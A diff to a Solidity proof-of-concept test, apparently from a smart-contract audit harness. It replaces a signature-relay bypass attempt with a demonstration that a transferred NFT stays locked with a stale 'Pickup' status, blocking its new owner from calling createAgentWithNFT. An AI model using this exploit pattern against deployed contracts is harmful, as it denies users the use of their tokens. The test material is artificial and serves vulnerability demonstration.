@@ -4,38 +4,49 @@ import "./ExhibitHarness.sol";
 
 contract SimpleNFT_434_L04_r1 {
     mapping(uint256 => address) public ownerOf;
-    function mint(address to, uint256 id) external {
-        ownerOf[id] = to;
-    }
+    function mint(address to, uint256 id) external { ownerOf[id] = to; }
+    function transfer(address to, uint256 id) external { ownerOf[id] = to; }
 }
 
 contract Exploit_434_L04_r1 is ExhibitHarness {
+    SimpleNFT_434_L04_r1 nft;
+    address alice = address(0xA11CE1);
+    address bob = address(0xB0B);
+
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_victim_signature", 1);
+        _attacker(alice);
 
-        SimpleNFT_434_L04_r1 nft = new SimpleNFT_434_L04_r1();
+        nft = new SimpleNFT_434_L04_r1();
         blueprint.setNFTContractAddress(address(nft));
+        nft.mint(alice, 0);
+        nft.mint(bob, 1);
 
-        address alice = address(0xA11CE1);
-        nft.mint(alice, 123);
-        bytes32 pid1 = keccak256("project1");
+        // Probe 1: Bob creates agent with fresh tokenId 1 -> succeeds
+        bytes32 pid1 = keccak256("p1");
+        vm.prank(bob);
+        bool okBefore = _probe("createAgentWithNFT", address(blueprint), _agentCalldata(pid1, 1));
+        assertTrue(okBefore, "probe1 should succeed");
+
+        // Attack: Alice uses tokenId 0, locking it as Pickup
+        bytes32 pidA = keccak256("pA");
         vm.prank(alice);
-        blueprint.createAgentWithNFT(pid1, "proposal1", address(0), "url1", 123);
+        blueprint.createAgentWithNFT(pidA, "proposal", address(0), "https://x", 0);
 
-        address bob = vm.addr(0xB0B);
-        nft.mint(bob, 123);
+        // Transfer NFT 0 to Bob
+        nft.transfer(bob, 0);
 
-        bytes32 pid2 = keccak256("project2");
-        string memory prop = "proposal2";
-        string memory url = "url2";
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid2, prop, url);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(0xB0B, digest);
-        bytes memory sig = abi.encodePacked(r, s, v);
+        // Probe 2: Bob tries tokenId 0 -> blocked by stale Pickup status
+        bytes32 pid2 = keccak256("p2");
+        vm.prank(bob);
+        bool okAfter = _probe("createAgentWithNFT", address(blueprint), _agentCalldata(pid2, 0));
+        assertFalse(okAfter, "Bob should be blocked");
+    }
 
-        address relayer = address(0xBEEF);
-        vm.prank(relayer);
-        bytes32 reqId = blueprint.createAgentWithSigWithNFT(pid2, prop, address(0), url, sig, 123);
-        assertTrue(reqId != bytes32(0), "bypass failed");
+    function _agentCalldata(bytes32 pid, uint256 tokenId) private pure returns (bytes memory) {
+        return abi.encodeWithSignature(
+            "createAgentWithNFT(bytes32,string,address,string,uint256)",
+            pid, "proposal", address(0), "https://x", tokenId
+        );
     }
 }
